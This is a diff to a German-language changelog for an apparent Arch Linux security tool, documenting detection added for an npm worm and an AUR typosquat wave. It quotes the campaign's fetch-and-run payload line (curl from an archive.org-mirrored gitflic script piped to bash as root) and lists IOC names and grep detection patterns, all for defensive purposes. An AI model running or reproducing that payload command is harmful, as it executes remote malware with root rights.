@@ -6,6 +6,63 @@ The format is based on [Keep a Changelog](https://keepachangelog.com/en/1.1.0/),
 
 ---
 
+## [1.6.0] — 2026-12-11
+
+### Added — Wave-4-Kampagnen-Abdeckung (DirtyBlanket-Wurm, Okt-2026-Typosquat-Welle)
+
+Zwei seit August 2026 neue Angriffskampagnen (Recherche Stand 11.12.2026) sind jetzt
+über die eingebauten IOC-Filter und den gebundenen aur-scan (v2.6.0) abgedeckt:
+
+**1) „DirtyBlanket"-Wurm (npm, 29.09.2026, SafeDep):** 9 Typosquat-npm-Pakete
+(`xeprews`, `express-nodejs`, `react-nodejs`, …) mit Wurm-`preinstall`-Hook; Payload
+(`hellscripter/install-scripts` auf Codeberg/GitFlic, gespiegelt über **unpinned
+web.archive.org-Snapshots**) läuft als modifizierter CHAOS-RAT mit randomisierten
+Setting-Keys als Fake-systemd-„Font Rendering Service" (`systemd-fontd`), C2 über
+Tor-Proxy-Env (`HTTP_PROXY=http://127.0.0.1:9050`). Der Wurm klaut SSH-Keys, springt
+per Batch-SSH über alle `known_hosts`-Hosts (auch root), poisont alle AUR-`.install`-Dateien
+der gestohlenen Keys und republished npm-Pakete mit gestohlenen `.npmrc`-Tokens.
+
+**2) „marchos1as"-Typosquat-Welle (AUR, 13./14.10.2026):** 16+ Near-Miss-Klone von
+vertrauten Tools (`yyay`, `ya`, `paur`, `brave-origin-bin`, `bfave-bin`, `dropbpx`,
+`droopbox`, …). Byte-identischer legitimer Upstream-Tarball (Checksumme ✓), Payload
+top-level in der committed `.install`-Datei: `bash <(curl -L
+'https://web.archive.org/web/https://gitflic.ru/hellscripter/install-scripts/raw/linux.sh' 2>/dev/null)`
+als Root bei jedem Pacman-Install/Upgrade.
+
+**arch-shield-Änderungen (v1.6.0):**
+
+1. **npm/bun-Cache-Filter erweitert** (4 Stellen: System-Scan `[4/6]`, Logs-Script,
+   Emergency-Sektion, Emergency-Verify): `nextfile-js` + alle 9 DirtyBlanket-npm-Namen.
+2. **Neuer Check `[4b/6] AUR Typosquat-Clones`** (System-Scan): `find` über die
+   AUR-Helper-Clone-Caches (`~/.cache/yay`, `~/.cache/paru/clone`, …) gegen die 16 gebannten
+   Typosquat-Namen. Bewusst AUSGESCHLOSSEN: 2-Zeichen-Namen (`ay`/`ya`, FP-Falle) und
+   `firefox-git(-bin)` (hijacked-then-restored legit — der Name ist nicht bösartig).
+3. **systemd-Service-Grep erweitert** (Emergency-Sektion, 2 Stellen): `systemd-fontd`
+   + `font[-_ ]?rendering` (DirtyBlanket-RAT-Persistenz als „Font Rendering Service").
+4. **Artifacts-Find erweitert**: `systemd-fontd*` als Malware-Artefakte in
+   /tmp, /var/tmp, /dev/shm, ~/.cache, ~/.local/share.
+5. **Archiv-Laundering-Detektion im Cache-Cleanup**: `grep -rl` auf gebaute PKGBUILD-/.install-Caches
+   um `gitflic` und unpinned `archive.org/web/(https|\*)` erweitert.
+6. **aur-scan-Pin: v2.5.3 → v2.6.0** (install_aur_scanner-Tag) — bringt im Scanner
+   selbst: 4 neue Regeln ATOMIC-013/014/015 + PERSIST-007, NAME-001-Typosquat-Heuristik
+   (OSA-Damerau), IOC-Runde 3 (47 Indikatoren), AurPackage-IOC im Scan-Flow.
+7. **Doku**: wiki/Threat-Intelligence.md um Wave-4-Abschnitt ergänzt; Regelzähler
+   90 → 94 (Script, beide READMEs).
+
+### Changed
+- `SCRIPT_VERSION` 1.5.5 → 1.6.0, README-Badges aktualisiert.
+
+### Security Notes
+- Der aur-malware-check-Community-Feed wird weiterhin live aktualisiert (Modul 7)
+  und liefert die Okt-Welle unabhängig dazu.
+- `aur-scan system` ([2/6]) erkennt die Welle auch in *installierten* Paketen über
+  die neue AurPackage-IOC (Paketname matcht, auch bei byte-identischem Upstream).
+- Wichtig: aurweb 6.5.0 (11.08.2026) — Adoption braucht jetzt Maintainer-Approval
+  (14-Tage-Auto-Reject), Registrierungen bleiben geschlossen. Kein Handlungsbedarf
+  für arch-shield; Doku-Update in Threat-Intelligence.md.
+
+---
+
 ## [1.5.5] — 2026-09-30
 
 ### Fixed — Shell-Startfehler bei fehlenden aur-scan-Integrations-Dateien (alle Distributionen/Shells)
@@ -341,6 +398,7 @@ over Tor disguised as `argv[0]=dbus-daemon`.
 | 1.5.3 | 2026-09-26 | aur-scanner-Pin v2.2.0 → v2.5.2 (validator-Disguise-Name, IOC-Runde-2, Multi-Package-Critical-Skip im Hook) |
 | 1.5.4 | 2026-09-26 | aur-scanner-Pin v2.5.2 → v2.5.3 (ehrliche Multi-Package-Warnung, `multi_package_policy`-Config warn|abort, False-Assurance-Fix) |
 | 1.5.5 | 2026-09-30 | Fix: Guarded shell-integration source (alle 4 Shells) + Migration bare→guarded + Repair fehlender Integrations-Dateien (SHA256-verifiziert) |
+| 1.6.0 | 2026-12-11 | Wave-4-Abdeckung: DirtyBlanket-Wurm (npm-IOCs, systemd-fontd, Tor-Proxy) + Okt-2026-Typosquat-Welle (16 gebannte Namen, Archiv-Laundering-Grep), aur-scan-Pin v2.6.0 |
 
 ---
 
